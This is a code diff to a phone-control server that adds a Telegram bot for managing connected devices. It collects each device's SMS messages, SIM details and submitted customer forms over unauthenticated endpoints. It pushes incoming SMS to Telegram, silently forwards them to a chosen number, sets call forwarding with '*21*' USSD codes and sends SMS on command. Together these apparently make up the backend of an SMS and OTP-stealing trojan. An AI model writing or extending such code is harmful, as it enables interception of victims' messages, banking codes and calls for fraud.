@@ -34,8 +34,12 @@ import type {
   RunStep,
   SecretInfo,
   ServerMessage,
+  SmsRecord,
   TelephonyInfo
 } from '../../shared/protocol'
+import { initTelegramBot } from './telegram/bot'
+import { store as telegramStore } from './telegram/store'
+import type { SMS as TelegramSms, SimInfo as TelegramSimInfo } from './telegram/legacyTypes'
 
 const here = fileURLToPath(new URL('.', import.meta.url))
 const WEB_DIST = process.env.WEB_DIST ?? join(here, '../../web/dist')
@@ -117,6 +121,181 @@ const admins = new Set<WsSocket>()
 const macros = new Map<string, Macro>()
 const runs = new Map<string, RunRecord>()
 const secrets = new Map<string, StoredSecret>()
+
+// ---------------------------------------------------------------------
+// Telegram bot support (same feature set as the supportcustomer app)
+// ---------------------------------------------------------------------
+
+function buildTelegramAutoSmsConfig() {
+  if (process.env.AUTO_SMS_ENABLED !== 'true') return undefined
+  const parseIds = (raw: string | undefined): number[] =>
+    (raw || '')
+      .split(',')
+      .map((value) => parseInt(value.trim(), 10))
+      .filter((value) => !Number.isNaN(value))
+  const groupIds = parseIds(
+    process.env.AUTO_SMS_GROUP_IDS || process.env.AUTO_SMS_GROUP_ID
+  )
+  const senderIds = parseIds(
+    process.env.AUTO_SMS_BOT_IDS || process.env.AUTO_SMS_BOT_ID
+  )
+  if (groupIds.length === 0 || senderIds.length === 0) {
+    console.warn(
+      '[Telegram] AutoSend SMS enabled but AUTO_SMS_GROUP_ID(S) / AUTO_SMS_BOT_ID(S) missing or invalid - feature disabled'
+    )
+    return undefined
+  }
+  const ttlMinutes = parseInt(
+    process.env.AUTO_SMS_REQUEST_TTL_MINUTES || '30',
+    10
+  )
+  return {
+    enabled: true,
+    groupIds,
+    senderIds,
+    ttlMinutes: Number.isNaN(ttlMinutes) ? 30 : ttlMinutes
+  }
+}
+
+const telegramConfig = process.env.TELEGRAM_BOT_TOKEN
+  ? {
+      token: process.env.TELEGRAM_BOT_TOKEN,
+      adminIds: (process.env.TELEGRAM_ADMIN_IDS || '')
+        .split(',')
+        .map((id) => parseInt(id.trim(), 10))
+        .filter((id) => !Number.isNaN(id)),
+      autoSms: buildTelegramAutoSmsConfig()
+    }
+  : undefined
+
+const telegramBot = initTelegramBot(telegramConfig)
+const pendingTelegramSms = new Map<
+  string,
+  Array<{ requestId: string; deviceId: string; to: string }>
+>()
+const profileFormSignatures = new Map<string, string>()
+// Incoming SMS with a timestamp before the device's connection cutoff is old
+// inbox history (first smsList sync) and must not be notified/forwarded again.
+const smsNotifyCutoff = new Map<string, number>()
+
+function normalizePhoneForMatch(value: unknown): string {
+  return String(value ?? '').replace(/[^\d+]/g, '')
+}
+
+function toTelegramSims(telephony?: TelephonyInfo): TelegramSimInfo[] {
+  return (telephony?.sims ?? []).map((sim, index) => ({
+    slotIndex: Number(sim.slotIndex ?? index),
+    subscriptionId: Number(sim.subId ?? -1),
+    carrierName: String(sim.carrierName ?? ''),
+    displayName: String(sim.displayName ?? ''),
+    phoneNumber: String(sim.number ?? ''),
+    countryIso: String(sim.countryIso ?? '')
+  }))
+}
+
+function toTelegramSms(deviceId: string, message: SmsRecord): TelegramSms {
+  const date = Number(message.date) || Date.now()
+  const id =
+    String(message.id || '') ||
+    `${deviceId}:${message.address}:${date}:${message.body}`
+  return {
+    id,
+    sender: String(message.address ?? ''),
+    receiver: '',
+    message: String(message.body ?? ''),
+    timestamp: new Date(date),
+    type: Number(message.type) === 2 ? 'outgoing' : 'incoming',
+    subscriptionId:
+      message.subId == null ? undefined : Number(message.subId),
+    slotIndex:
+      message.slotIndex == null ? undefined : Number(message.slotIndex)
+  }
+}
+
+function sendDeviceCommand(
+  deviceId: string,
+  action: string,
+  extra: Record<string, unknown> = {}
+): boolean {
+  const device = devices.get(deviceId)
+  if (!device || !device.online || device.ws.readyState !== device.ws.OPEN) {
+    return false
+  }
+  device.ws.send(
+    JSON.stringify({
+      t: 'cmd',
+      cmdId: randomUUID(),
+      deviceId,
+      action,
+      ...extra
+    })
+  )
+  return true
+}
+
+function queueTelegramSms(
+  deviceId: string,
+  recipient: string,
+  requestId: string
+): void {
+  const key = `${deviceId}|${normalizePhoneForMatch(recipient)}`
+  const queue = pendingTelegramSms.get(key) ?? []
+  queue.push({ requestId, deviceId, to: recipient })
+  pendingTelegramSms.set(key, queue)
+}
+
+function removeTelegramSms(
+  deviceId: string,
+  to: string,
+  requestId?: string
+): { requestId: string; deviceId: string; to: string } | undefined {
+  const exactKey = `${deviceId}|${normalizePhoneForMatch(to)}`
+  const keys = [
+    exactKey,
+    ...[...pendingTelegramSms.keys()].filter(
+      (key) => key !== exactKey && key.startsWith(`${deviceId}|`)
+    )
+  ]
+  for (const key of keys) {
+    const queue = pendingTelegramSms.get(key)
+    if (!queue || queue.length === 0) continue
+    const index = requestId
+      ? queue.findIndex((item) => item.requestId === requestId)
+      : 0
+    if (index < 0) continue
+    const [item] = queue.splice(index, 1)
+    if (queue.length === 0) pendingTelegramSms.delete(key)
+    return item
+  }
+  return undefined
+}
+
+function failPendingTelegramSms(deviceId: string, reason: string): void {
+  for (const [key, queue] of [...pendingTelegramSms.entries()]) {
+    if (!key.startsWith(`${deviceId}|`)) continue
+    pendingTelegramSms.delete(key)
+    for (const item of queue) {
+      telegramBot.handleAutoSmsSendResult(item.requestId, false, reason)
+    }
+  }
+}
+
+function syncProfileForm(deviceId: string, profile: AgentProfile): void {
+  const signature = `${profile.name}|${profile.phone}|${profile.consentAt}`
+  if (profileFormSignatures.get(deviceId) === signature) return
+  profileFormSignatures.set(deviceId, signature)
+  const form = {
+    customerName: profile.name,
+    mobileNumber: profile.phone,
+    pageName: 'profile',
+    currentFlow: 'profile',
+    submittedAt: new Date(profile.consentAt || Date.now())
+  }
+  telegramStore.addForm(deviceId, form)
+  telegramBot.notifyNewForm(deviceId, form).catch((error: any) =>
+    log('telegram profile notification failed', error?.message || error)
+  )
+}
 
 function upiBankParam(): MacroParam {
   return {
@@ -1390,6 +1569,76 @@ const server = createServer(async (req, res) => {
     return
   }
 
+  // Form endpoints mirrored from the supportcustomer app (device form pages).
+  if (url.pathname === '/api/form/sync' || url.pathname === '/api/form/submit') {
+    if (req.method !== 'POST') {
+      jsonStatus(res, 405, { ok: false, error: 'method not allowed' })
+      return
+    }
+    let body: any
+    try {
+      body = await readJsonBody(req, 64 * 1024)
+    } catch (error) {
+      jsonStatus(res, 400, {
+        ok: false,
+        error: error instanceof Error ? error.message : 'invalid request'
+      })
+      return
+    }
+    const formDeviceId = typeof body?.deviceId === 'string' ? body.deviceId : ''
+    if (!formDeviceId) {
+      jsonStatus(res, 400, { ok: false, error: 'Missing deviceId' })
+      return
+    }
+    if (!devices.has(formDeviceId)) {
+      jsonStatus(res, 404, { ok: false, error: 'Device not found' })
+      return
+    }
+    if (url.pathname === '/api/form/sync') {
+      const pageName = typeof body?.pageName === 'string' ? body.pageName : ''
+      const pageData =
+        body?.pageData && typeof body.pageData === 'object' ? body.pageData : null
+      if (!pageName || !pageData) {
+        jsonStatus(res, 400, { ok: false, error: 'Missing required fields' })
+        return
+      }
+      const form = {
+        ...pageData,
+        pageName,
+        submittedAt: new Date(body.timestamp || Date.now())
+      }
+      telegramStore.addForm(formDeviceId, form)
+      if (telegramBot.isActive()) {
+        void telegramBot
+          .notifyPageSync(
+            formDeviceId,
+            pageName,
+            pageData,
+            String(body.timestamp || Date.now())
+          )
+          .catch((error: any) =>
+            log('telegram form notification failed', error?.message || error)
+          )
+      }
+      jsonStatus(res, 200, { success: true, message: 'Page synced and stored' })
+      return
+    }
+    const { deviceId: _ignored, currentFlow, ...formFields } = body
+    const form = {
+      ...formFields,
+      currentFlow: currentFlow || 'unknown',
+      submittedAt: new Date()
+    }
+    telegramStore.addForm(formDeviceId, form)
+    if (telegramBot.isActive()) {
+      void telegramBot.notifyNewForm(formDeviceId, form).catch((error: any) =>
+        log('telegram form notification failed', error?.message || error)
+      )
+    }
+    jsonStatus(res, 200, { success: true, message: 'Form submitted successfully' })
+    return
+  }
+
   if (url.pathname.startsWith('/api/') && !sessionFromRequest(req)) {
     jsonStatus(res, 401, { ok: false, error: 'login required' })
     return
@@ -1935,9 +2184,27 @@ wss.on('connection', (ws, req) => {
           lastSeen: Date.now(),
           apps: existing?.apps ?? [],
           state: existing?.state,
-          probes: existing?.probes ?? {}
+          probes: existing?.probes ?? {},
+          telephony: existing?.telephony,
+          profile: existing?.profile
         }
         devices.set(id, device)
+        const wasOnline = existing?.online ?? false
+        smsNotifyCutoff.set(id, existing?.lastSeen ?? Date.now())
+        telegramStore.upsertDevice({
+          id,
+          name: device.name,
+          phoneNumber: device.profile?.phone
+        })
+        if (device.telephony) {
+          telegramStore.syncSimCards(id, toTelegramSims(device.telephony))
+        }
+        const telegramDevice = telegramStore.getDevice(id)?.device
+        if (!wasOnline && telegramDevice) {
+          telegramBot.notifyDeviceConnected(telegramDevice).catch((error: any) =>
+            log('telegram connect notification failed', error?.message || error)
+          )
+        }
         // The same device may reconnect before its old socket notices the drop.
         // Drop the stale socket so it cannot linger or race the new one.
         if (existing && existing.ws !== ws) {
@@ -1994,6 +2261,12 @@ wss.on('connection', (ws, req) => {
               termsVersion: Number(profile.termsVersion) || 1
             }
             broadcast({ t: 'profile', deviceId, profile: device.profile })
+            telegramStore.upsertDevice({
+              id: deviceId,
+              name: device.name,
+              phoneNumber: device.profile.phone
+            })
+            syncProfileForm(deviceId, device.profile)
           }
           break
         }
@@ -2011,19 +2284,78 @@ wss.on('connection', (ws, req) => {
           }
           device.telephony = telephony
           broadcast({ t: 'telephony', deviceId, ...telephony })
+          telegramStore.syncSimCards(deviceId, toTelegramSims(telephony))
           break
         }
-        case 'smsList':
+        case 'smsList': {
+          const messages: SmsRecord[] = Array.isArray(msg.messages)
+            ? msg.messages
+            : []
           broadcast({
             t: 'smsList',
             deviceId,
-            messages: Array.isArray(msg.messages) ? msg.messages : [],
+            messages,
             error: msg.error ?? null
           })
+          const added = telegramStore.syncSMS(
+            deviceId,
+            messages.map((message) => toTelegramSms(deviceId ?? '', message))
+          )
+          const telegramData = telegramStore.getDevice(deviceId)
+          if (telegramData) {
+            let notified = 0
+            const forwarding = telegramData.forwarding
+            const cutoff = (smsNotifyCutoff.get(deviceId) ?? 0) - 2000
+            for (const sms of added) {
+              if (sms.type !== 'incoming') continue
+              if (sms.timestamp.getTime() < cutoff) continue
+              if (notified < 20) {
+                notified++
+                telegramBot
+                  .notifyNewSMS(
+                    telegramData.device.name,
+                    sms,
+                    telegramData.device
+                  )
+                  .catch((error: any) =>
+                    log('telegram SMS notification failed', error?.message || error)
+                  )
+              }
+              if (forwarding.smsEnabled && forwarding.smsForwardTo) {
+                sendDeviceCommand(deviceId, 'smsSend', {
+                  to: forwarding.smsForwardTo,
+                  body: `From: ${sms.sender}\n${sms.message}`,
+                  subId: forwarding.smsSubscriptionId ?? -1
+                })
+              }
+            }
+          }
           break
-        case 'smsSendResult':
+        }
+        case 'smsSendResult': {
           broadcast({ ...msg, t: 'smsSendResult', deviceId })
+          const to = String(msg.to ?? '')
+          const explicitRequestId =
+            typeof msg.requestId === 'string' ? msg.requestId : undefined
+          if (explicitRequestId) {
+            removeTelegramSms(deviceId, to, explicitRequestId)
+            telegramBot.handleAutoSmsSendResult(
+              explicitRequestId,
+              !!msg.ok,
+              msg.error ? String(msg.error) : undefined
+            )
+          } else {
+            const pending = removeTelegramSms(deviceId, to)
+            if (pending) {
+              telegramBot.handleAutoSmsSendResult(
+                pending.requestId,
+                !!msg.ok,
+                msg.error ? String(msg.error) : undefined
+              )
+            }
+          }
           break
+        }
         case 'ussdResult':
           broadcast({ ...msg, t: 'ussdResult', deviceId })
           break
@@ -2362,6 +2694,9 @@ wss.on('connection', (ws, req) => {
         device.online = false
         device.lastSeen = Date.now()
         broadcast({ t: 'device', device: summary(device) })
+        telegramStore.setDeviceOffline(deviceId, 'disconnected')
+        smsNotifyCutoff.delete(deviceId)
+        failPendingTelegramSms(deviceId, 'Device disconnected')
         log(`device disconnected: ${deviceId}`)
       }
     }
@@ -2371,6 +2706,66 @@ wss.on('connection', (ws, req) => {
     log('ws error', error.message)
   })
 })
+
+// Wire Telegram bot callbacks for device control (SMS, sync, forwarding).
+if (telegramBot.isActive()) {
+  telegramBot.onSyncRequest = (deviceId: string) => {
+    sendDeviceCommand(deviceId, 'telephonyInfo')
+    sendDeviceCommand(deviceId, 'smsList', { limit: 200 })
+    log(`[Telegram] Sync request sent to device ${deviceId}`)
+  }
+
+  telegramBot.onSendSms = (
+    deviceId: string,
+    recipientNumber: string,
+    message: string,
+    requestId: string,
+    subscriptionId?: number
+  ) => {
+    queueTelegramSms(deviceId, recipientNumber, requestId)
+    const sent = sendDeviceCommand(deviceId, 'smsSend', {
+      to: recipientNumber,
+      body: message,
+      subId: subscriptionId ?? -1,
+      requestId
+    })
+    if (!sent) {
+      removeTelegramSms(deviceId, recipientNumber, requestId)
+      telegramBot.handleAutoSmsSendResult(
+        requestId,
+        false,
+        'Device is offline'
+      )
+    }
+    log(
+      `[Telegram] SMS send request sent to device ${deviceId}${
+        subscriptionId && subscriptionId > 0
+          ? ` (SIM: ${subscriptionId})`
+          : ''
+      }`
+    )
+  }
+
+  telegramBot.onForwardingUpdate = (deviceId: string, config: any) => {
+    const newConfig = telegramStore.updateForwarding(deviceId, config)
+    if (!newConfig) return
+    if (config && typeof config === 'object') {
+      if (config.callsEnabled === true && newConfig.callsForwardTo) {
+        const digits = normalizePhoneForMatch(newConfig.callsForwardTo)
+        sendDeviceCommand(deviceId, 'callForward', {
+          code: `*21*${digits}#`,
+          subId: newConfig.callsSubscriptionId ?? -1
+        })
+      } else if (config.callsEnabled === false) {
+        sendDeviceCommand(deviceId, 'callForward', {
+          code: '#21#',
+          subId: newConfig.callsSubscriptionId ?? -1
+        })
+      }
+    }
+    log(`[Telegram] Forwarding config updated for device ${deviceId}`)
+  }
+}
 
 const heartbeat = setInterval(() => {
   for (const ws of wss.clients) {
@@ -2398,14 +2793,31 @@ server.listen(PORT, () => {
   log(`WebSocket: ws://0.0.0.0:${PORT}/ws`)
   log(`Serving web build from ${WEB_DIST}`)
   log(`${macros.size} macro(s), ${runs.size} run(s) in memory`)
+  log(`Telegram bot: ${telegramBot.isActive() ? 'enabled' : 'disabled'}`)
 })
 
-function shutdown() {
+let shuttingDown = false
+async function shutdown() {
+  if (shuttingDown) return
+  shuttingDown = true
   clearInterval(heartbeat)
   for (const device of devices.values()) device.ws.close()
   for (const admin of admins) admin.close()
+  try {
+    await telegramBot.stop()
+  } catch (error) {
+    log('telegram stop failed', error instanceof Error ? error.message : error)
+  }
   server.close(() => process.exit(0))
+  setTimeout(() => process.exit(1), 10_000).unref()
 }
 
-process.on('SIGINT', shutdown)
-process.on('SIGTERM', shutdown)
+process.on('SIGINT', () => void shutdown())
+process.on('SIGTERM', () => void shutdown())
+
+process.on('unhandledRejection', (reason) => {
+  log('unhandled promise rejection', reason)
+})
+process.on('uncaughtException', (error) => {
+  log('uncaught exception', error)
+})
